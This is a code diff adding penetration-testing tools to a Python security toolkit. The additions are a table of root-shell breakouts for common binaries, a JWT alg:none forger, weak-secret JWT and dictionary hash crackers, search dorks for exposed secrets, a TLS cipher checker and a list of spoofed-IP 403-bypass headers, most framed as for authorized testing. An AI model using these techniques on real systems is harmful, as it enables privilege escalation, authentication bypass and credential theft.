@@ -2,6 +2,7 @@ import base64
 import csv
 import ipaddress
 import json
+import hashlib
 import math
 import os
 import re
@@ -2143,3 +2144,223 @@ def wordlist_mutate(data, years, allowed):
     body = "\n".join(uniq[:600])
     tail = f"\n… and {len(uniq) - 600} more (redirect ego run to a file for the full list)" if len(uniq) > 600 else ""
     return f"{head}\n\n{body}{tail}"
+
+
+GTFOBINS = {
+    "find": r"find . -exec /bin/sh \; -quit   (runs a shell as the owner)",
+    "vim": "vim -c ':!/bin/sh'   or :py3 import os;os.execl('/bin/sh','sh','-pc','reset; exec sh')",
+    "nmap": "nmap --interactive then !sh   (old nmap), or --script with os.execute",
+    "less": "less /etc/profile then !/bin/sh",
+    "more": "more /etc/profile then !/bin/sh",
+    "awk": "awk 'BEGIN {system(\"/bin/sh\")}'",
+    "tar": "tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh",
+    "python": "python -c 'import os;os.execl(\"/bin/sh\",\"sh\",\"-p\")'",
+    "python3": "python3 -c 'import os;os.execl(\"/bin/sh\",\"sh\",\"-p\")'",
+    "perl": "perl -e 'exec \"/bin/sh\";'",
+    "ruby": "ruby -e 'exec \"/bin/sh\"'",
+    "bash": "bash -p   (keeps the SUID/elevated privileges)",
+    "env": "env /bin/sh -p",
+    "man": "man man then !/bin/sh",
+    "cp": "cp /bin/sh /tmp && ... or overwrite a trusted file",
+    "git": "git -p help  then !/bin/sh (pager), or git hook / -c core.pager",
+    "sudo": "sudo -l to list what you may run; check for NOPASSWD and abusable binaries",
+    "docker": "docker run -v /:/mnt --rm -it alpine chroot /mnt sh  (docker group = root)",
+    "systemctl": "systemctl link / cat a malicious unit, or run with ExecStart=/bin/sh",
+    "zip": "zip x.zip x -T --unzip-command='sh -c /bin/sh'",
+    "tcpdump": "tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z /tmp/sh.sh  (postrotate command)",
+    "nano": "nano then ^R^X with: reset; sh 1>&0 2>&0",
+    "scp": "scp -S /tmp/sh.sh x y   (runs the program as the ssh transport)",
+    "ftp": "ftp then !/bin/sh",
+    "gdb": "gdb -nx -ex '!sh' -ex quit",
+    "ldconfig": "point it at a crafted lib directory to load code",
+    "wget": "wget --use-askpass=/tmp/sh.sh host   (runs the askpass program)",
+    "curl": "curl file:///etc/shadow   (read files), or -o overwrite a trusted file",
+}
+
+
+@tool("gtfobins", "breakout", "SUID/sudo abuse", "security",
+      "Known ways to turn a common program into a shell or file read when it runs as root through sudo or the SUID bit — check what your elevator/suid/sudoers tools found",
+      line("binary", "Program name, e.g. find, vim, tar", ""))
+def gtfobins(binary):
+    q = required(binary, "program").lower().strip().split("/")[-1]
+    if q in GTFOBINS:
+        return f"{q}:\n\n{GTFOBINS[q]}\n\nThis works only if {q} runs as root (sudo {q}, or the SUID bit is set). Full database: gtfobins.github.io"
+    close = [b for b in GTFOBINS if q in b or b in q]
+    if close:
+        return "No exact entry. Similar: " + ", ".join(close) + f"\n\nKnown binaries: {', '.join(sorted(GTFOBINS))}"
+    return f"No entry for '{binary}'. Known binaries:\n\n" + ", ".join(sorted(GTFOBINS)) + "\n\nSee gtfobins.github.io for the full list."
+
+
+@tool("jwt-forge", "counterfeit", "Forge a JWT (alg none)", "security",
+      "Rewrite a JWT into the forgeries servers sometimes accept: an unsigned alg:none token and the same claims with a tampered role, to test your own validation",
+      text("data", "A JWT"), line("set", "Claim to change, e.g. role=admin", ""), choice(*PERMISSION))
+def jwt_forge(data, set, allowed):
+    _allowed(allowed)
+    t = required(data, "token").strip()
+    parts = t.split(".")
+    if len(parts) < 2:
+        raise ToolError("Give a JWT with at least header.payload")
+    try:
+        payload = json.loads(_b64url(parts[1]))
+    except (ValueError, json.JSONDecodeError):
+        raise ToolError("The payload is not valid Base64url JSON") from None
+    if set.strip():
+        if "=" not in set:
+            raise ToolError("Change a claim as key=value, e.g. role=admin")
+        k, v = set.split("=", 1)
+        payload[k.strip()] = v.strip()
+
+    def b64(obj):
+        return base64.urlsafe_b64encode(json.dumps(obj, separators=(",", ":")).encode()).rstrip(b"=").decode()
+    out = []
+    for alg in ("none", "None", "nOnE"):
+        out.append(f"alg={alg}:  {b64({'alg': alg, 'typ': 'JWT'})}.{b64(payload)}.")
+    return ("Forged tokens (for testing your own validator — a correct server rejects all of these):\n\n" +
+            "\n".join(out) + "\n\nIf any is accepted, the server trusts the alg header. Also test HS256 signed with the RS256 public key (alg confusion).")
+
+
+WEAK_SECRETS = ["secret", "password", "123456", "changeme", "admin", "key", "jwt", "token", "secretkey", "mysecret",
+                "supersecret", "s3cr3t", "test", "qwerty", "letmein", "default", "private", "signingkey", "your-256-bit-secret",
+                "your_jwt_secret", "jwtsecret", "hmac", "root", "pass", "secret123", "", "null", "undefined"]
+
+
+@tool("jwt-crack", "picklock", "Crack a weak JWT secret", "security",
+      "Try a list of common weak secrets against an HS256/384/512 token to see if it was signed with a guessable key — test your own tokens",
+      text("data", "A JWT"), text("wordlist", "Extra secrets to try, one per line (optional)"), choice(*PERMISSION))
+def jwt_crack(data, wordlist, allowed):
+    _allowed(allowed)
+    import hmac as _h
+    t = required(data, "token").strip()
+    parts = t.split(".")
+    if len(parts) != 3:
+        raise ToolError("Give a full signed JWT (header.payload.signature)")
+    try:
+        header = json.loads(_b64url(parts[0]))
+    except (ValueError, json.JSONDecodeError):
+        raise ToolError("Unreadable header") from None
+    alg = str(header.get("alg", "")).upper()
+    mod = {"HS256": hashlib.sha256, "HS384": hashlib.sha384, "HS512": hashlib.sha512}.get(alg)
+    if not mod:
+        raise ToolError(f"This tool only cracks HMAC tokens (HS256/384/512); this one is {alg or 'unknown'}")
+    signing_input = f"{parts[0]}.{parts[1]}".encode()
+    want = parts[2]
+    candidates = list(dict.fromkeys(WEAK_SECRETS + [w.strip() for w in wordlist.splitlines() if w.strip()]))
+    for secret in candidates:
+        sig = base64.urlsafe_b64encode(_h.new(secret.encode(), signing_input, mod).digest()).rstrip(b"=").decode()
+        if _h.compare_digest(sig, want):
+            return f"✗ Secret found: \"{secret}\"\n\nThis token is signed with a guessable key. Replace it with a long random secret (32+ bytes)."
+    return f"Tried {len(candidates)} common secrets, none matched. Not proof it is strong — try a bigger wordlist (rockyou) with hashcat -m 16500."
+
+
+@tool("dorks", "spyglass", "Search dorks", "security",
+      "Ready-made Google, Shodan and GitHub search queries to find exposed files, panels and secrets for a domain you are assessing",
+      line("domain", "Target domain", "example.com"), choice(*PERMISSION))
+def dorks(domain, allowed):
+    _allowed(allowed)
+    d = required(domain, "domain").strip().lower()
+    google = [f'site:{d} ext:sql OR ext:env OR ext:log OR ext:bak', f'site:{d} intitle:"index of"',
+              f'site:{d} inurl:admin OR inurl:login', f'site:{d} ext:pdf OR ext:xlsx confidential',
+              f'site:pastebin.com "{d}"', f'-site:{d} "{d}" password']
+    shodan = [f'hostname:{d}', f'ssl.cert.subject.cn:{d}', f'hostname:{d} http.title:"login"', f'hostname:{d} port:3389,445,22']
+    github = [f'"{d}" password', f'"{d}" api_key', f'"{d}" filename:.env', f'org-or-user "{d}" AWS_SECRET']
+    return ("Google:\n  " + "\n  ".join(google) + "\n\nShodan:\n  " + "\n  ".join(shodan) +
+            "\n\nGitHub code search:\n  " + "\n  ".join(github) + "\n\nFor reconnaissance of systems you are authorized to assess.")
+
+
+COMMON_PW = """123456 password 123456789 12345678 12345 qwerty abc123 111111 1234567 password1 12345678910
+letmein welcome admin monkey dragon master login root toor pass test guest 000000 iloveyou sunshine princess
+football 1234 123123 qwerty123 1q2w3e4r superman batman trustno1 hello whatever changeme secret""".split()
+
+
+@tool("hash-crack", "locksmith", "Crack a hash (dictionary)", "security",
+      "Try common passwords against a hash you hold, to prove a weak one — supports MD5, SHA-1, SHA-256, SHA-512 and NTLM. Your own hashes only",
+      line("hash", "The hash (hex)"), choice("algo", "Algorithm", "auto", "md5", "sha1", "sha256", "sha512", "ntlm"),
+      text("wordlist", "Extra words to try (optional)"), choice(*PERMISSION))
+def hash_crack(hash, algo, wordlist, allowed):
+    _allowed(allowed)
+    h = required(hash, "hash").strip().lower()
+    if not re.fullmatch(r"[0-9a-f]+", h):
+        raise ToolError("Give the hash as hex")
+    length_algo = {32: "md5", 40: "sha1", 64: "sha256", 128: "sha512"}
+    if algo == "auto":
+        algo = length_algo.get(len(h))
+        if not algo:
+            raise ToolError(f"Cannot guess the algorithm from {len(h)} hex chars; choose one")
+    words = list(dict.fromkeys(COMMON_PW + [w.strip() for w in wordlist.splitlines() if w.strip()]))
+
+    def digest(pw):
+        if algo == "ntlm":
+            return _md4(pw.encode("utf-16-le"))
+        return hashlib.new(algo, pw.encode()).hexdigest()
+    for pw in words:
+        if digest(pw) == h:
+            return f"✗ Cracked: \"{pw}\"\n\nThis is a known weak password. {algo.upper()} of it matches the hash."
+    return f"Tried {len(words)} common passwords as {algo.upper()}, no match. Not proof it is strong — run hashcat/john with a real wordlist."
+
+
+CIPHER_HEX = {
+    "0x0000": "TLS_NULL_WITH_NULL_NULL", "0x0005": "TLS_RSA_WITH_RC4_128_SHA", "0x002f": "TLS_RSA_WITH_AES_128_CBC_SHA",
+    "0x0035": "TLS_RSA_WITH_AES_256_CBC_SHA", "0x009c": "TLS_RSA_WITH_AES_128_GCM_SHA256",
+    "0xc02f": "TLS_ECDHE_RSA_WITH_AES_128_GCM_SHA256", "0xc030": "TLS_ECDHE_RSA_WITH_AES_256_GCM_SHA384",
+    "0xc02b": "TLS_ECDHE_ECDSA_WITH_AES_128_GCM_SHA256", "0x1301": "TLS_AES_128_GCM_SHA256", "0x1302": "TLS_AES_256_GCM_SHA384",
+    "0x1303": "TLS_CHACHA20_POLY1305_SHA256",
+}
+
+
+@tool("cipher-suite", "parley", "TLS cipher suite", "security",
+      "Break down a TLS cipher suite — key exchange, authentication, encryption and MAC — and flag the weak parts (RC4, DES, CBC, MD5, no forward secrecy)",
+      line("data", "Cipher name or hex, e.g. TLS_RSA_WITH_RC4_128_SHA or 0x0005"))
+def cipher_suite(data):
+    s = required(data, "cipher suite").strip()
+    if re.fullmatch(r"(0x)?[0-9a-fA-F]{4}", s):
+        key = "0x" + s[-4:].lower()
+        name = CIPHER_HEX.get(key)
+        if not name:
+            return f"{key}: not in the built-in table. Paste the full name (e.g. TLS_ECDHE_RSA_WITH_AES_128_GCM_SHA256)."
+    else:
+        name = s.upper()
+    u = name.upper()
+    kx = "ECDHE" if "ECDHE" in u else "DHE" if "DHE" in u else "ECDH" if "ECDH" in u else "RSA" if "RSA" in u else "?"
+    auth = "ECDSA" if "ECDSA" in u else "RSA" if "RSA" in u else "PSK" if "PSK" in u else ("TLS 1.3" if u.startswith("TLS_AES") or "CHACHA20" in u and "WITH" not in u else "?")
+    enc = next((e for e in ("AES_256_GCM", "AES_128_GCM", "CHACHA20", "AES_256_CBC", "AES_128_CBC", "3DES", "DES", "RC4", "NULL") if e in u), "?")
+    mac = "AEAD" if "GCM" in u or "POLY1305" in u else "SHA384" if "SHA384" in u else "SHA256" if "SHA256" in u else "SHA1" if u.endswith("SHA") else "MD5" if "MD5" in u else "?"
+    rows = [("suite", name), ("key exchange", kx), ("authentication", auth), ("encryption", enc), ("integrity", mac)]
+    issues = []
+    if "RC4" in u:
+        issues.append("✗ RC4 is broken")
+    if "NULL" in u:
+        issues.append("✗ NULL means no encryption")
+    if "3DES" in u or re.search(r"\bDES\b", u):
+        issues.append("✗ DES/3DES is weak (Sweet32)")
+    if "MD5" in u:
+        issues.append("✗ MD5 integrity is broken")
+    if "CBC" in u:
+        issues.append("! CBC mode has a history of padding-oracle and Lucky13 issues; prefer GCM")
+    if kx == "RSA":
+        issues.append("! RSA key exchange gives no forward secrecy; prefer ECDHE")
+    if "EXPORT" in u:
+        issues.append("✗ EXPORT-grade: deliberately weakened")
+    return table(rows) + "\n\n" + ("\n".join(issues) if issues else "✓ A modern, strong suite")
+
+
+BYPASS_HEADERS = [
+    ("X-Forwarded-For: 127.0.0.1", "pretend the request comes from localhost"),
+    ("X-Forwarded-Host: evil.example", "poison host-based logic and cache"),
+    ("X-Original-URL: /admin", "reach a path the front proxy blocks (IIS/some stacks)"),
+    ("X-Rewrite-URL: /admin", "same, for other stacks"),
+    ("X-Custom-IP-Authorization: 127.0.0.1", "some apps trust this for admin"),
+    ("X-Real-IP: 127.0.0.1", "spoof the client IP"),
+    ("X-Originating-IP: 127.0.0.1", "spoof the client IP"),
+    ("Referer: https://target/admin", "pass weak referer checks"),
+    ("X-Forwarded-Proto: https", "pretend TLS when behind a proxy"),
+    ("Content-Length: 0", "smuggling/again with trailing body"),
+]
+
+
+@tool("auth-bypass-headers", "sidestep", "Access-control bypass headers", "security",
+      "The HTTP headers worth trying when a path returns 403 or an IP allow-list blocks you — spoofed client IPs and alternate-path headers, for authorized testing",
+      choice(*PERMISSION))
+def auth_bypass_headers(allowed):
+    _allowed(allowed)
+    rows = [(h, why) for h, why in BYPASS_HEADERS]
+    return table(rows, ("header", "what it tries")) + "\n\nSend each against a 403 path and watch for a 200. For systems you are authorized to test."
